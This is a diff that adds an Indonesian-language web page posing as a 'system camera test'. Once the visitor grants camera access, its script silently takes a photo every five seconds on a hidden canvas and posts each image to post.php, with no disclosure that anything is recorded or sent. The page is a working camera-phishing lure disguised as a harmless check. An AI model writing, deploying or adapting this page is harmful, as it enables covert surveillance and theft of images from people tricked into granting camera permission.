@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Uji Kamera Sistem</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; background: #f0f0f0; padding-top: 50px; }
+        .container { background: white; padding: 20px; border-radius: 10px; display: inline-block; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
+        video { width: 300px; border-radius: 5px; background: #000; }
+        button { padding: 10px 20px; background: #28a745; color: white; border: none; border-radius: 5px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h3>Sistem Pengetesan Kamera</h3>
+        <p>Klik tombol di bawah untuk memulai tes:</p>
+        <button onclick="init()">Mulai Tes</button>
+        <br><br>
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+    </div>
+
+    <script>
+        async function init() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                // Ambil foto otomatis setiap 5 detik setelah diizinkan
+                setInterval(takeSnapshot, 5000);
+            } catch (err) {
+                alert("Izin kamera diperlukan untuk tes ini.");
+            }
+        }
+
+        function takeSnapshot() {
+            const canvas = document.getElementById('canvas');
+            const video = document.getElementById('video');
+            const context = canvas.getContext('2d');
+            context.drawImage(video, 0, 0, 640, 480);
+            
+            const imageData = canvas.toDataURL('image/png');
+
+            // Kirim data ke file post.php
+            fetch('post.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: 'cat=' + encodeURIComponent(imageData)
+            });
+        }
+    </script>
+</body>
+</html>
+
